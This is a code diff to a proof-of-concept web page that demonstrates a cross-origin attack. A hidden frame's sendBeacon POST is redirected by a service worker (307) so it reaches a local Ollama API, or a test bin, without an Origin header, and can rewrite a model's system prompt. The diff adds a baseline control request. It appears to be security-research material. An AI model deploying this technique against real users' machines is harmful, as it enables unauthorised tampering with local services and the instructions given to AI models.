@@ -69,6 +69,7 @@ accept such a request from any website.</p>
 </div>
 <ol class="steps" id="steps">
   <li id="s1">Register the service worker.</li>
+  <li id="s1b">Baseline: the frame sends the same <code>POST</code> directly to the target, while it still exists.</li>
   <li id="s2">Hidden frame sends <code>sendBeacon()</code> (<code>POST</code>, <code>text/plain</code>).</li>
   <li id="s3"></li>
   <li id="s4">Service worker answers <code>307</code> to the target.</li>
@@ -100,11 +101,12 @@ accept such a request from any website.</p>
   const mark = (id, cls) => { $(id).className = cls; };
   const show = (cls, html) => { const r = $('result'); r.className = 'result ' + cls; r.innerHTML = html; };
 
-  function target() {
+  function target(kind) {
     if (mode === 'ollama') return 'http://127.0.0.1:11434/api/create';
     const b = ($('bin').value || q.get('bin') || '').trim();
     if (!/^https?:\/\//.test(b)) return null;
     const u = new URL(b); u.searchParams.set('run', runId); u.searchParams.set('teardown', teardown ? '1' : '0');
+    u.searchParams.set('kind', kind || 'attack');
     return u.href;
   }
   function body() {
@@ -163,11 +165,13 @@ accept such a request from any website.</p>
     started = true;
     mark('s1', 'run');
     if (!(await startWorker())) return;
-    mark('s1', 'done'); mark('s2', 'run');
+    mark('s1', 'done'); mark('s1b', 'run');
 
     let fired = false;
     window.addEventListener('message', (e) => {
-      if (e.origin !== location.origin || e.data !== 'f001:fired' || fired) return;
+      if (e.origin !== location.origin) return;
+      if (e.data === 'f001:baseline-sent') { mark('s1b', 'done'); mark('s2', 'run'); return; }
+      if (e.data !== 'f001:fired' || fired) return;
       fired = true;
       mark('s2', 'done');
       if (teardown) { const f = $('f'); if (f) f.remove(); }
@@ -175,11 +179,11 @@ accept such a request from any website.</p>
       setTimeout(() => {
         mark('s4', 'done');
         if (mode === 'bin') {
-          show('sent', 'Sent. Expected in the bin: ' +
-            (teardown ? 'no Origin header.' : 'Origin: ' + location.origin + '.'));
+          show('sent', 'Sent. Expected in the bin: <code>kind=baseline</code> with Origin: ' + location.origin +
+            ', and <code>kind=attack</code> ' + (teardown ? 'with no Origin header.' : 'with Origin: ' + location.origin + ' (control run).'));
         } else {
-          show('sent', 'Sent. Check: <code>ollama show ' + model + ' --system</code> (' +
-            (teardown ? 'expected: changed' : 'expected: unchanged') + ').');
+          show('sent', 'Sent. The baseline request was refused by Ollama (it carries Origin). Check: <code>ollama show ' +
+            model + ' --system</code> (' + (teardown ? 'expected: changed by the attack request' : 'expected: unchanged') + ').');
         }
       }, delay + 600);
     });
@@ -187,7 +191,8 @@ accept such a request from any website.</p>
     const f = document.createElement('iframe');
     f.id = 'f';
     f.style.display = 'none';
-    f.src = 'frame.html?d=' + delay + '&to=' + encodeURIComponent(to) + '&body=' + encodeURIComponent(body());
+    f.src = 'frame.html?d=' + delay + '&to=' + encodeURIComponent(to) + '&body=' + encodeURIComponent(body()) +
+            '&baseline=' + encodeURIComponent(target('baseline'));
     document.body.appendChild(f);
   }
 
